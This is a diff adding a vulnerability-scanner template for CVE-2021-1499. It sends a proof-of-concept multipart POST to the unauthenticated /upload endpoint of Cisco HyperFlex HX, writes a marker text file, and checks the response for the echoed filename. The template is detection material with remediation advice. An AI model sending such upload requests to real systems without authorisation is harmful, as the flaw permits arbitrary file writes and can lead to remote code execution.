@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-hyperflex-upload
+CVEId: "CVE-2021-1499"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/upload"
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocHx1"
+    PostData: "--TssPocHx1
+Content-Disposition: form-data; name=\"x\"; filename=\"tsconv9c2e8b.txt\"
+Content-Type: text/plain
+
+ts7f3a9c2e8b1d4p6
+--TssPocHx1--
+"
+    AdditionalParams: ''
+    Remark: "未鉴权 multipart 上传，响应回显落盘文件名"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      {"result": "filename:
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.1'
+Fingerprint: Cisco HyperFlex
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Cisco HyperFlex HX upload 任意文件上传漏洞
+    Description: |
+      Cisco HyperFlex HX 数据平台 /upload 接口未做鉴权，任意 multipart 上传的文件被写入磁盘，响应回显落盘路径。
+      判定依据：正常请求不会返回 {"result": "filename: ... 结构，只有上传真实成功才回显。
+      已知边界：本探测版仅写入一个含固定标记的 txt 文件；该漏洞常与路径可解析配置组合导致 RCE。
+    Solution: |
+      升级 HyperFlex HX 至官方修复版本；限制 /upload 的访问来源。
+  en:
+    Name: Cisco HyperFlex HX upload Arbitrary File Upload
+    Description: |
+      The /upload endpoint of Cisco HyperFlex HX requires no authentication; uploaded files are written to disk and the response echoes the stored filename.
+      Detection: the {"result": "filename: structure only appears after a real upload.
+      Known limits: this probe only writes a marker txt file.
+    Solution: |
+      Upgrade HyperFlex HX to the patched release; restrict access to /upload.
